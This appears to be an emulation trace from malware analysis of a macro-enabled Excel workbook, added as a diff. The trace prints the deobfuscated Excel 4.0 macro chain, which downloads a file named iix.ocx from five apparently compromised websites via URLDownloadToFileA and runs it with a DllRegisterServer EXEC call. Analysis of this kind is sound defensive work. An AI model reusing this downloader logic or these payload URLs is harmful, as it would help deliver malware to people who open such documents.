@@ -1,0 +1,21 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: EFEWFWXV!C1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: EFEWFWXV!C1
+XLM:C6                                           , FullEvaluation    , FORMULA("D""&""l""&""lR""&""egister""&""Serve""&""r",C9)
+XLM:C6                                           , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://revueagricole.com/wp-admin/iJDi9Hbqe/"",""..\iix.ocx"",0,0)",C15)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://revueagricole.com/wp-admin/iJDi9Hbqe/","..\iix.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:C6                                           , FullEvaluation    , FORMULA("IF(KKLD<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://sudaneseacademy.com/wp-admin/VjXNzK7L0uuJsdM9PKi/"",""..\iix.ocx"",0,0))",C17)
+XLM:C6                                           , FullEvaluation    , FORMULA("IF(KKLD1<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://galabet.blog/2np65ok/IZgE/"",""..\iix.ocx"",0,0))",C19)
+XLM:C6                                           , FullEvaluation    , FORMULA("IF(KKLD2<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://didorenko.org/review/cAAweb70J2VO/"",""..\iix.ocx"",0,0))",C21)
+XLM:C6                                           , FullEvaluation    , FORMULA("IF(KKLD3<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://frankiesfamily.org/cgi-bin/jc3CSTWMVQDE9J7h6/"",""..\iix.ocx"",0,0))",C23)
+XLM:C6                                           , FullEvaluation    , FORMULA("IF(KKLD4<0, CLOSE(0),)",C25)
+XLM:C6                                           , FullEvaluation    , FORMULA("EXEC(""C:\Windows\SysWow64\ ..\iix.ocx,""&KKLD8)",C27)
+XLM:C6                                           , FullEvaluation    , true
+XLM:C15                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://revueagricole.com/wp-admin/iJDi9Hbqe/","..\iix.ocx",0,0)
+XLM:C17                                          , FullEvaluation    , IF(KKLD<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://sudaneseacademy.com/wp-admin/VjXNzK7L0uuJsdM9PKi/","..\iix.ocx",0,0))
+XLM:C19                                          , FullEvaluation    , IF(KKLD1<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://galabet.blog/2np65ok/IZgE/","..\iix.ocx",0,0))
+XLM:C21                                          , FullEvaluation    , IF(KKLD2<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://didorenko.org/review/cAAweb70J2VO/","..\iix.ocx",0,0))
+XLM:C23                                          , FullEvaluation    , IF(KKLD3<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://frankiesfamily.org/cgi-bin/jc3CSTWMVQDE9J7h6/","..\iix.ocx",0,0))
+XLM:C25                                          , FullEvaluation    , IF(KKLD4<0,CLOSE(0),)
+XLM:C27                                          , HostAction        , EXEC("C:\Windows\SysWow64\ ..\iix.ocx,D""&""l""&""lR""&""egister""&""Serve""&""r")
+XLM:C31                                          , FullEvaluation    , RETURN()
